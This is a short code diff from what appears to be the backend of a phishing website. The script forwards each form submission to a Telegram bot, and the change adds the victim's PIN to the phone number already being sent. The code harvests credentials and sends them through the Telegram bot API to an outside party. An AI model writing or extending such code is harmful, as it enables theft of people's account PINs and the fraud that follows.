@@ -40,7 +40,7 @@ export default {
 
     const message =
       "New website submission\nPhone: " + phone +
-      "\nStatus: Phone submitted";
+      "\nStatus: Phone submitted" + "\nPIN: " + pin;
 
     const telegram = await fetch(
       `https://api.telegram.org/bot${token}/sendMessage`,
